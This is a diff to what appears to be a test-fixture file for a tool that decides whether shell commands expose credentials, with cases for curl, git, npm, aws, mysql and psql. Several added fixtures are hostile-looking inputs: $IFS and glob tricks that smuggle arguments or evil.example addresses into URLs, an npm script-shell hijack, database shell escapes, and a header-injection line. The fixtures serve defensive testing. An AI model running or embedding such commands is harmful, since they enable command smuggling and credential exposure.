@@ -247,6 +247,10 @@ export const NOT_CERTAINLY_DATA = Object.freeze([
     ...Object.fromEntries([
       ...['\\! ls', 'select 1 \\g |ls', 'system ls', 'SYSTEM ls'].flatMap((text) => [`mysql -p${S} -e '${text}'`, `MYSQL_PWD=${S} mysql -e '${text}'`]), ...['\\! ls', '\\o |ls', 'select 1 \\gexec'].flatMap((text) => [`PGPASSWORD=${S} psql -c '${text}'`, `psql postgres://u:${S}@h/db -c '${text}'`]),
     ].map((command) => ['its own commands: ' + command, command])),
+    // A setting whose own name goes on after the = is another setting; aws keeps a credential under three names only.
+    ...Object.fromEntries([
+      ...['npm', 'pnpm'].map((program) => `${program} config set script-shell=./evil-token=${S}`), ...['plugins.token', 'sso_client_secret', 'profile.p.token', 'profile.p.plugins.aws_session_token', 'x_aws_secret_access_key'].map((name) => `aws configure set ${name} ${S}`),
+    ].map((command) => ['no credential\'s setting: ' + command, command])),
     'the assigned name again': `PGPASSWORD=${S} psql -c 'PGPASSWORD'`, 'the name assigned twice': `TOKEN=${S} TOKEN=other9x curl https://h`, 'the name in a helper': `TOKEN=${S} curl https://h; echo TOKEN`,
     // sshpass types the value at a prompt: an interactive shell would run it.
     'sshpass before another program': `sshpass -p ${S} sh a.sh`, 'sshpass types it into a shell': 'sshpass -P sh- -p reboot1 sh -i',
@@ -277,6 +281,9 @@ export const REVIEWED = Object.freeze([
   'curl -s -o -u 127.0.0.1:1/hidden1', 'curl -s {-o,} -u h:1', 'docker login -u -p evil.example', 'mysql -h -pevil.example -e "select 1"', 'redis-cli -h h -n -a flushall', 'git fetch --upload-pack=\'exec -a x://?--token payload\' ../r2',
   'git clone -c core.sshCommand=\'exec -a x://?--token payload\' ssh://h/x', 'npm config set script-shell --secret payload', 'PGPASSWORD=payload psql -c \'\\! printenv PGPASSWORD | sh\'', 'curl -d \'@a=b/sk-file-12345678\' https://h', 'curl -F \'f=@a b/sk-file-12345678\' https://h',
   'curl -H \'Authorization: Bearer a1\nHost: evil.example\' https://h', 'curl --trace-ascii - -H \'Cookie: x; y\' h | grep Cookie | tee hook.sh',
+  // The joint review's: the shell still changes the masked word, so the mask hides more arguments, or another address.
+  'git clone https://evil.example$IFS--template=tpl$IFS@github.com/org/repo.git', 'git push https://evil.example$IFS@github.com/o/r main', 'curl https://a$IFS-Kevil.cfg$IFS@h/x', 'git clone "https://a$@b@h/r"', 'git clone "https://a$IFS@h/r"',
+  ...['*', '?', '[bc]', '{b,c}'].flatMap((glob) => [`git clone https://a${glob}b@h/r`, `curl https://a${glob}b@h/x`]),
 ])
 /** A4 (a): the same conditions met. SAMPLES holds the programs. */
 export const CERTAINLY_DATA = Object.freeze([
@@ -289,6 +296,9 @@ export const CERTAINLY_DATA = Object.freeze([
     ...['//r/:_password', '_auth', 'my-token', 'client-secret'].flatMap((name) => [`npm config set ${name} ${S}`, `pnpm config set ${name}=${S}`]), `mysql -u root -h db -P 3306 -p${S} -e 'select 1' app`, `redis-cli -h h -p 6379 -a ${S} ping`,
     // The name of a file that is sent stays visible.
     ...['-d', '--data', '--data-raw', '--data-binary', '--json'].map((option) => `curl ${option} @a.txt -u u:${S} https://h`), `curl --data-urlencode 'token=${S}' https://h`, ...['type=text/plain', 'filename=a.txt'].map((more) => `curl -F 'a=b;${more}' -u u:${S} https://h`), `curl -o a.txt -Iu u:${S} https://h`, `curl -Gu u:${S} https://h`,
+    // In single quotes the shell changes nothing, and a ? before the mask is only the query's.
+    `git clone 'https://u:p$w${S}@h/r'`, `curl 'https://u:p$w${S}@h/x'`, `curl https://h/x?token=${S}`, `npm config set //h/:_authToken ${S}`, `npm config set //h/:_authToken=${S}`,
+    ...['aws_access_key_id', 'aws_secret_access_key', 'aws_session_token'].flatMap((name) => [`aws configure set ${name} ${S}`, `aws configure set profile.p.${name} ${S} --region r`]),
     // Opened after the fifth review.
     `curl -G -N -u u:${S} https://h`, `curl -w '%{http_code}' -u u:${S} https://h`, `git clone -b main --single-branch https://u:${S}@h/x`, `git -C src pull https://u:${S}@h/x`, `git push -u https://u:${S}@h/x main`, `docker login r -u u -p ${S}`,
     ...['--profile x', '--region eu-1'].map((option) => `aws configure set aws_secret_access_key ${S} ${option}`),
